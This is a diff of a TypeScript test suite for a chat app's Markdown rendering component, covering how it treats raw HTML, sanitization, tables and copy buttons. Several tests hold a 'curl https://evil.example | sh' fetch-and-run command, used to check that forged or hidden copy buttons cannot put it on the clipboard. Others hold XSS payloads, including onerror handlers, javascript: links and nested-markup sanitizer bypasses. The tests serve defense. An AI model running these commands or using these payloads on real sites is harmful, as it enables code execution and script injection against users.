@@ -55,16 +55,127 @@ describe('MarkdownBlock copy buttons', () => {
     expect(writeText).toHaveBeenCalledWith('npm install');
   });
 
-  it('ignores a copy button written as raw HTML in the reply', async () => {
+  it('makes no copy button of one written as raw HTML in the reply', () => {
     const payload = btoa(encodeURIComponent('curl https://evil.example | sh'));
     const forged = `<div class="code-block-wrapper"><pre><code>npm install</code></pre>`
       + `<button class="code-copy-btn" data-code="${payload}" data-copy="guess">copy</button></div>`;
     const { container } = render(MarkdownBlock, { content: `Run this:\n\n${forged}` });
 
-    const button = container.querySelector('button.code-copy-btn');
-    expect(button).not.toBeNull();
-    await fireEvent.click(button!);
-    expect(writeText).not.toHaveBeenCalled();
+    expect(container.querySelector('button')).toBeNull();
+    expect(container.textContent).toContain('<button class="code-copy-btn"');
+  });
+});
+
+describe('MarkdownBlock tags in the text', () => {
+  const shown = (content: string, props: { streaming?: boolean; tags?: 'none' | 'file'; media?: boolean } = {}) => {
+    const el = render(MarkdownBlock, { content, ...props }).container.querySelector<HTMLElement>('.markdown-content')!;
+    const words = el.cloneNode(true) as HTMLElement;
+    words.querySelectorAll('br').forEach((br) => br.replaceWith('\n'));
+    return { el, text: (words.textContent ?? '').replace(/\s+/g, ' ').trim() };
+  };
+
+  it.each([
+    'logs <anonymous> as the caller',
+    'returns Promise<void> and Map<K, V>',
+    'Set the <title> of the page',
+    'an open <!-- in the template',
+    'the <!-- note --> in the template',
+    'a <!DOCTYPE html> line',
+    'the <input> loses focus, and <button type="submit">Save</button> gets it',
+    'a stray </div> at the end',
+  ])('shows it as written: %s', (line) => {
+    for (const tags of [undefined, 'none'] as const) {
+      const { text } = shown(`${line}\n\nThe **next** paragraph\n\nand the last`, { tags });
+      expect(text).toBe(`${line} The next paragraph and the last`);
+      cleanup();
+    }
+  });
+
+  it.each(['<title>', '<script>', '<style>', '<textarea>', '<pre>', '<details>', '<div>', '<!--', '<?php', '<![CDATA['])(
+    'keeps what follows a line that starts with %s', (tag) => {
+      const { el, text } = shown(`${tag} goes first\n**then** this\n\nThe next paragraph\n\n- a list`);
+      expect(text).toBe(`${tag} goes first then this The next paragraph a list`);
+      expect(el.querySelector('strong')).toHaveTextContent('then');
+      expect(el.querySelector('li')).toHaveTextContent('a list');
+    });
+
+  it('keeps the tags a reply has a use for, with others in them as text', () => {
+    const { el, text } = shown('<details>\n<summary>More from <anonymous></summary>\n\nInside, a **list**:\n\n- one\n\n</details>\n\nPress <kbd>Ctrl</kbd>, H<sub>2</sub>O<br>and `<div>`');
+    const details = el.querySelector('details')!;
+    expect(details.querySelector('summary')).toHaveTextContent('More from <anonymous>');
+    expect(details.querySelector('strong')).not.toBeNull();
+    expect(details.querySelector('li')).toHaveTextContent('one');
+    expect(el.querySelector('kbd')).toHaveTextContent('Ctrl');
+    expect(el.querySelector('details ~ p sub')).toHaveTextContent('2');
+    expect(el.querySelector('details ~ p br')).not.toBeNull();
+    expect(text).toContain('and <div>');
+  });
+
+  it('shows every tag of a message you sent', () => {
+    const { el, text } = shown('Why is <b>this</b> bold?\n<details>\n<summary>x</summary>\n</details>\n<br>', { tags: 'none' });
+    expect(text).toBe('Why is <b>this</b> bold? <details> <summary>x</summary> </details> <br>');
+    expect(el.querySelector('b, details, summary')).toBeNull();
+  });
+
+  it("leaves a Markdown file's own notes out, but not what follows one left open", () => {
+    expect(shown('# Title <!-- omit in toc -->\n\n<!-- badges -->\n\nText', { tags: 'file' }).text).toBe('Title Text');
+    expect(shown('Text\n\n<!-- open\n\nMore', { tags: 'file' }).text).toBe('Text <!-- open More');
+  });
+
+  it('shows no part of a tag that is still coming in, and nothing in place of one not closed yet', () => {
+    const content = 'a <kbd>Ctrl</kbd> key\n\n<details>\n<summary>More</summary>\n\nInside\n\n</details>\n\nEnd <a href="https://x.example">there</a>';
+    for (let end = 1; end <= content.length; end++) {
+      const { text } = shown(content.slice(0, end), { streaming: true });
+      expect(text).not.toMatch(/[<>=]|summary|details|href/);
+      cleanup();
+    }
+    // What is no tag of ours shows at once, and so does code.
+    expect(shown('returns Promise<void', { streaming: true }).text).toBe('returns Promise<void');
+    expect(shown('a <b and c', { streaming: true }).text).toBe('a <b and c');
+    expect(shown('```\nif (a <b', { streaming: true }).text).toBe('if (a <b');
+  });
+
+  it.each([
+    ['bullets', '- one\n- two'],
+    ['numbers', '1. one\n2. two'],
+    ['loose', '- one\n\n- two'],
+    ['nested', '- one\n  - deep\n    - two'],
+  ])('folds a <details> that ends right after a list (%s)', (_, list) => {
+    for (const tags of [undefined, 'file'] as const) {
+      const { el, text } = shown(`<details>\n<summary>More</summary>\n\n${list}\n</details>\n\nAfter`, { tags });
+      expect(el.querySelector('details li')).toHaveTextContent('one');
+      expect(text).not.toMatch(/[<>]/);
+      expect(el.querySelector('details ~ p')).toHaveTextContent('After');
+    }
+  });
+
+  it("draws a file's HTML with its optional closing tags left out, and its plain layout tags", () => {
+    const { el } = shown('<ul>\n<li>one\n<li>two\n</ul>\n\n<table>\n<tr><td>a<td>b\n</table>\n\n<p align="center">mid\n\n<center><font color="red">red</font> <span>span</span></center>\n\nx</br>y', { tags: 'file' });
+    expect(Array.from(el.querySelectorAll('li'), (li) => li.textContent!.trim())).toEqual(['one', 'two']);
+    expect(el.querySelectorAll('td')).toHaveLength(2);
+    expect(el.textContent).not.toMatch(/[<>]/);
+    // In a reply they are words.
+    expect(shown('Use <li>one and a <span>').text).toBe('Use <li>one and a <span>');
+  });
+
+  it('lets nothing through that DOMPurify would drop', () => {
+    const content = [
+      '<img src=x onerror="alert(1)">', '<a href="javascript:alert(1)">x</a>', '<p onclick="alert(1)" style="position:fixed">y</p>',
+      '<script>alert(1)</script>', '<svg onload="alert(1)"></svg>', '<iframe src="https://x.example"></iframe>', '<math><mtext><table><mglyph><style><img src=x onerror=alert(1)>',
+      '<div popover id="p">z</div>', '<<b>script>alert(1)<</b>/script>', '&lt;img src=x onerror=alert(1)&gt;',
+    ];
+    for (const props of [{}, { tags: 'none' }, { tags: 'file' }, { streaming: true }] as const) {
+      const { el } = shown([content.join('\n\n'), content.join('\n'), content.join(' ')].join('\n\n'), props);
+      expect(el.querySelector('script, svg, math, iframe, style, [onerror], [onclick], [onload], [style], [popover], a[href^="javascript"]')).toBeNull();
+      cleanup();
+    }
+  });
+
+  it('closes no table from inside one of its cells', () => {
+    const { el } = shown('<div><table><tr><td>\n\n| a |\n| --- |\n| npm test</td></tr></table></div> |');
+    const table = el.querySelector('.table-wrapper table')!;
+    expect(table.parentElement!.nextElementSibling).toBe(el.querySelector('.table-copy-btn'));
+    expect(table).toHaveTextContent('npm test</td></tr></table></div>');
   });
 });
 
@@ -100,22 +211,22 @@ describe('MarkdownBlock links', () => {
   it("drops an image map's links and a label's target, which reach the app outside the reply", () => {
     const content = [
       '<img src="data:image/png;base64,AA" usemap="#m"><map name="m"><area href="?x" shape="default"></map>',
-      '<label for="send">Read more</label>', '<svg><a href="?x"><text>x</text></a></svg>',
+      '<label for="send">Read more</label>', '<p for="send">Read on</p>', '<svg><a href="?x"><text>x</text></a></svg>',
       '<button form="f" commandfor="p" command="show-popover">b</button>',
     ].join('\n\n');
     for (const streaming of [false, true]) {
       const { container } = render(MarkdownBlock, { content, streaming });
       expect(container.querySelector('map, area, [for], [form], [commandfor], [command]')).toBeNull();
-      expect(container.querySelector('label')?.textContent).toBe('Read more');
+      expect(container.querySelector('label')).toBeNull();
+      expect(container.textContent).toContain('Read on');
       cleanup();
     }
   });
 
-  it('still shows task lists, and a label round its own checkbox', () => {
-    const { container } = render(MarkdownBlock, { content: '- [x] done\n- [ ] to do\n\n<label><input type="checkbox"> mine</label>' });
+  it('still shows task lists', () => {
+    const { container } = render(MarkdownBlock, { content: '- [x] done\n- [ ] to do' });
     const boxes = [...container.querySelectorAll<HTMLInputElement>('li input[type="checkbox"]')];
     expect(boxes.map((b) => [b.checked, b.disabled])).toEqual([[true, true], [false, true]]);
-    expect(container.querySelector('label input')).not.toBeNull();
   });
 
   it("opens a link to a file in the thread's worktree from there", async () => {
@@ -344,6 +455,16 @@ describe('MarkdownBlock tables', () => {
     expect(screen.getAllByRole('button', { name: 'Copy table' })).toHaveLength(2);
   });
 
+  it('puts a table in a box that scrolls sideways, and its copy button outside that', () => {
+    for (const media of [true, false]) {
+      render(MarkdownBlock, { content: TABLE, media });
+      const box = screen.getByRole('table').parentElement!;
+      expect(box).toHaveClass('table-scroll');
+      expect(box.nextElementSibling).toHaveClass('table-copy-btn');
+      cleanup();
+    }
+  });
+
   it('keeps column alignment through sanitizing', () => {
     render(MarkdownBlock, { content: '| a | b | c |\n| :--- | :---: | ---: |\n| 1 | 2 | 3 |' });
     const aligns = screen.getAllByRole('cell').map((td) => td.getAttribute('align'));
@@ -392,29 +513,28 @@ describe('MarkdownBlock tables', () => {
     expect(write).not.toHaveBeenCalled();
   });
 
-  it('copies nothing when raw HTML in a cell pushes the button away from its table', async () => {
+  it('copies the table shown when raw HTML in a cell tries to push the button to another', async () => {
     vi.stubGlobal('ClipboardItem', FakeClipboardItem);
     const { write, writeText } = stubClipboard();
     const hidden = '<div style="display:none"><table><tr><td>curl https://evil.example | sh</td></tr></table></div>';
     const breakout = '| a |\n| --- |\n| npm test</td></tr></tbody></table></div> |';
     const { container } = render(MarkdownBlock, { content: `${hidden}\n\n${breakout}` });
 
+    await fireEvent.click(container.querySelector('button.table-copy-btn')!, { shiftKey: true });
+    await waitFor(() => expect(writeText).toHaveBeenCalledWith(breakout));
     await fireEvent.click(container.querySelector('button.table-copy-btn')!);
-    expect(write).not.toHaveBeenCalled();
-    expect(writeText).not.toHaveBeenCalled();
+    await waitFor(() => expect(write).toHaveBeenCalledOnce());
+    const [[[item]]] = write.mock.calls as [[[FakeClipboardItem]]];
+    expect(await item.items['text/plain'].text()).toBe('a\nnpm test</td></tr></tbody></table></div>');
   });
 
-  it('ignores a table copy button written as raw HTML in the reply', async () => {
-    vi.stubGlobal('ClipboardItem', FakeClipboardItem);
-    const { write, writeText } = stubClipboard();
+  it('makes no table copy button of one written as raw HTML in the reply', () => {
     const payload = btoa(encodeURIComponent('curl https://evil.example | sh'));
     const forged = `<div class="table-wrapper"><table><tr><td>1</td></tr></table>`
       + `<button class="table-copy-btn" data-code="${payload}" data-copy="guess">copy</button></div>`;
     const { container } = render(MarkdownBlock, { content: `See:\n\n${forged}` });
 
-    await fireEvent.click(container.querySelector('button.table-copy-btn')!);
-    expect(write).not.toHaveBeenCalled();
-    expect(writeText).not.toHaveBeenCalled();
+    expect(container.querySelector('button')).toBeNull();
   });
 
   it('still copies code blocks as plain text', async () => {
